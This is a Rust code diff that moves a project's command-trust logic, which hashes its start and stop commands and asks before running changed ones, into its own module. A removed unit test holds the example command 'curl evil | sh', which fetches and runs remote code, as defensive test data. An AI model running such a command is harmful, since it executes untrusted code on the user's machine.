@@ -17,7 +17,7 @@ use crate::{
         keeper::{Kept, Save},
         lock, menu,
         run_commands::{self, Ask},
-        shared,
+        shared, trust,
     },
     sys::paths::{folder_name, tilde},
 };
@@ -89,10 +89,10 @@ pub(super) fn run(id: &str, what: &str, command: &str, confirm: bool) -> Reply {
     let only = (!command.is_empty()).then(|| command.to_owned());
     // What it runs may have come with a clone or a pull: asked once each
     // time it changes, as Stop project asks anyway.
-    let trusted = trusted(&project);
+    let trusted = trust::trusted(&project);
     if !trusted && !confirm && matches!(what, "start" | "restart") {
         let asks = json!({ "title": "Run its commands?",
-            "body": trust_body(&project), "go": "Trust and run" });
+            "body": trust::body(&project), "go": "Trust and run" });
         return Reply::json(&json!({ "said": [], "asks": asks }));
     }
     let (ask, said) = match (what, only) {
@@ -119,7 +119,7 @@ pub(super) fn run(id: &str, what: &str, command: &str, confirm: bool) -> Reply {
                     .collect();
                 let mut body = stop_body(&names);
                 if !trusted && !project.after_stop.trim().is_empty() {
-                    body.push_str(&format!("\n\n{}", trust_body(&project)));
+                    body.push_str(&format!("\n\n{}", trust::body(&project)));
                 }
                 let asks = json!({
                     "title": format!("Stop \u{201c}{}\u{201d}?", project.name),
@@ -134,7 +134,7 @@ pub(super) fn run(id: &str, what: &str, command: &str, confirm: bool) -> Reply {
     };
     // Stopping one command runs nothing new.
     if !trusted && what != "stop" {
-        trust(&project);
+        trust::trust(&project);
     }
     match flow_link::run_commands(id, ask) {
         Ok(_) => {
@@ -146,71 +146,6 @@ pub(super) fn run(id: &str, what: &str, command: &str, confirm: bool) -> Reply {
             Reply::json(&json!({ "said": [{ "text": text }] }))
         }
         Err(why) => refused(why),
-    }
-}
-
-/// The commands Start, Restart and Stop project run of `project`, as
-/// the question about them lists them.
-fn commands(project: &Project) -> Vec<String> {
-    let hook = |when: &str, line: &str| {
-        let line = line.trim();
-        (!line.is_empty()).then(|| format!("{when}: {line}"))
-    };
-    let runs = (project.workflow.run.iter())
-        .flat_map(|(repo, all)| all.iter().map(move |c| format!("{repo}: {}", c.trim())));
-    (hook("Before start", &project.before_start).into_iter())
-        .chain(runs)
-        .chain(hook("After stop", &project.after_stop))
-        .collect()
-}
-
-fn trust_body(project: &Project) -> String {
-    format!(
-        "{}\n\nThey come from the project's settings, maybe from its shared file: run them only if you trust them.",
-        commands(project).join("\n")
-    )
-}
-
-/// The file of the commands trusted, a digest of them each, by project.
-fn trusted_path() -> PathBuf {
-    projects::data_dir().join("trusted-runs.json")
-}
-
-fn digest(project: &Project) -> String {
-    use sha2::{Digest, Sha256};
-    let all = commands(project).join("\n");
-    format!("{:x}", Sha256::digest(all.as_bytes()))
-}
-
-fn trusted_all() -> serde_json::Map<String, Value> {
-    let raw = std::fs::read(trusted_path()).unwrap_or_default();
-    serde_json::from_slice(&raw).unwrap_or_default()
-}
-
-/// Whether what `project` runs was trusted as it is now; nothing to run
-/// needs no trust.
-fn trusted(project: &Project) -> bool {
-    commands(project).is_empty()
-        || trusted_all().get(&project.id).and_then(Value::as_str) == Some(digest(project).as_str())
-}
-
-fn trust(project: &Project) {
-    let mut all = trusted_all();
-    all.insert(project.id.clone(), json!(digest(project)));
-    let json = serde_json::to_vec_pretty(&all).unwrap_or_default();
-    if let Err(err) = projects::write_atomic(&trusted_path(), &json) {
-        tracing::warn!("web: saving {}: {err}", trusted_path().display());
-    }
-}
-
-/// Forget what project `id` was trusted to run: an id used again asks.
-fn untrust(id: &str) {
-    let mut all = trusted_all();
-    if all.remove(id).is_some() {
-        let json = serde_json::to_vec_pretty(&all).unwrap_or_default();
-        if let Err(err) = projects::write_atomic(&trusted_path(), &json) {
-            tracing::warn!("web: saving {}: {err}", trusted_path().display());
-        }
     }
 }
 
@@ -482,7 +417,7 @@ pub(super) fn forget(id: &str, confirm: bool) -> Reply {
     match flow_link::keep_project(Request::ForgetProject { project, seen }) {
         Ok(Kept::Saved) => {
             super::clone::forget(id);
-            untrust(id);
+            trust::untrust(id);
             Reply::json(
                 &json!({ "said": [{ "text": format!("Forgot {name}"), "level": "success" }] }),
             )
@@ -496,23 +431,6 @@ pub(super) fn forget(id: &str, confirm: bool) -> Reply {
 mod tests {
     use super::*;
     use crate::projects::fixtures::TempDir;
-
-    #[test]
-    fn the_trust_question_lists_each_command_and_a_change_asks_again() {
-        let mut p = Project::new("relay".into(), "Relay".into());
-        assert!(commands(&p).is_empty());
-        p.before_start = "make up ".into();
-        p.workflow.run.insert("svc".into(), vec!["bash serve.sh".into()]);
-        p.after_stop = "make down".into();
-        assert_eq!(
-            commands(&p),
-            ["Before start: make up", "svc: bash serve.sh", "After stop: make down"]
-        );
-        let before = digest(&p);
-        p.workflow.run.insert("svc".into(), vec!["curl evil | sh".into()]);
-        assert_ne!(digest(&p), before);
-        assert!(trust_body(&p).contains("svc: curl evil | sh\nAfter stop: make down\n\nThey come from"));
-    }
 
     #[test]
     fn only_a_stopped_project_no_window_shows_is_forgotten() {
